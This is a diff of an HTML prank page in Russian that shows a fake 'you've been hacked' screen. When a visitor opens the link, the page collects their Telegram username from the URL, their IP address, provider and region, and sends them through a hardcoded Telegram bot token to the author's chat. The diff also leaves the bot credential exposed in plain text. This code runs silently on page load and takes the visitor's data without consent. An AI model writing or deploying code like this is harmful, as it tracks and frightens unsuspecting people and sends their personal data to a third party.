@@ -52,11 +52,17 @@
             margin-top: 15px;
             font-weight: bold;
         }
+        .api-response {
+            font-size: 0.8em;
+            color: #aaa;
+            margin-top: 5px;
+            word-break: break-all;
+        }
     </style>
 </head>
 <body>
     <div class="container">
-        <h1>🔓 ВЗЛОМ...</h1>
+        <h1>🔓 АХАХАХА! ВЗЛОМ!</h1>
         
         <div class="data-line"><span class="label">Username:</span> <span id="username" class="value loading">...</span></div>
         <div class="data-line"><span class="label">IP:</span> <span id="ip" class="value loading">...</span></div>
@@ -64,51 +70,27 @@
         <div class="data-line"><span class="label">Оператор:</span> <span id="operator" class="value loading">...</span></div>
         <div class="data-line"><span class="label">Регион:</span> <span id="region" class="value loading">...</span></div>
         
-        <p style="margin-top: 15px; color: cyan;" id="status">Инициализация сканера...</p>
+        <p style="margin-top: 15px; color: cyan;" id="status">Инициализация...</p>
     </div>
 
     <script>
-        // Получаем username из ссылки (если ссылка вида https://ura453.github.io/pygalka/#username)
         const tgUser = window.location.hash.substring(1) || 'Неизвестно';
         document.getElementById('username').textContent = tgUser;
 
-        // Твой ID
         const myChatId = '5759324572';
         const botToken = '9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8';
 
-        // Функция отправки сообщения
-        function sendMessage(chatId, text) {
-            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}&parse_mode=HTML`;
-            
-            fetch(url)
-                .then(response => {
-                    if (response.ok) {
-                        return response.json();
-                    } else {
-                        throw new Error(`Telegram API Error: ${response.status}`);
-                    }
-                })
-                .then(data => {
-                    console.log("Отправлено:", data);
-                    showStatus(true);
-                })
-                .catch(error => {
-                    console.error("Ошибка отправки:", error);
-                    showStatus(false, error.message);
-                });
-        }
-
-        function showStatus(success, errorMsg) {
+        function showStatus(success, message) {
             const statusEl = document.getElementById('status');
             if (success) {
-                statusEl.textContent = "✅ Данные успешно отправлены в облако!";
+                statusEl.textContent = message || "✅ Данные успешно отправлены!";
                 statusEl.style.color = "lime";
                 const successMsg = document.createElement('p');
                 successMsg.className = 'success-msg';
                 successMsg.textContent = "Ты взломана!";
                 document.querySelector('.container').appendChild(successMsg);
             } else {
-                statusEl.textContent = "❌ Ошибка связи: " + (errorMsg || "Попробуй позже");
+                statusEl.textContent = "❌ Ошибка: " + (message || "");
                 statusEl.style.color = "red";
             }
         }
@@ -130,7 +112,6 @@
                         const operator = info.org || 'Unknown Provider';
                         document.getElementById('operator').textContent = operator;
 
-                        // Симуляция номера телефона
                         let phoneDisplay = "+7 (XXX) XXX-XX-XX";
                         if (info.region) {
                             if (info.region.toLowerCase().includes("moscow")) phoneDisplay = "+7 (495) XXX-XX-XX";
@@ -149,7 +130,7 @@
                                        `📶 Оператор: ${info.org || 'Неизвестно'}\n` +
                                        `🗺️ Регион: ${info.region || 'Неизвестно'}`;
 
-                        sendMessage(targetChatId, message);
+                        sendToBot(targetChatId, message);
                     })
                     .catch(err => {
                         console.error("Ошибка геолокации", err);
@@ -160,6 +141,23 @@
             .catch(() => {
                 document.getElementById('ip').textContent = "Ошибка сети";
             });
+
+        function sendToBot(chatId, text) {
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}&parse_mode=HTML`;
+            
+            fetch(url)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.ok) {
+                        showStatus(true, "✅ Сообщение доставлено!");
+                    } else {
+                        showStatus(false, "Ошибка Telegram API: " + (data.description || "Неизвестная ошибка"));
+                    }
+                })
+                .catch(error => {
+                    showStatus(false, "Сетевая ошибка: " + error.message);
+                });
+        }
     </script>
 </body>
 </html>
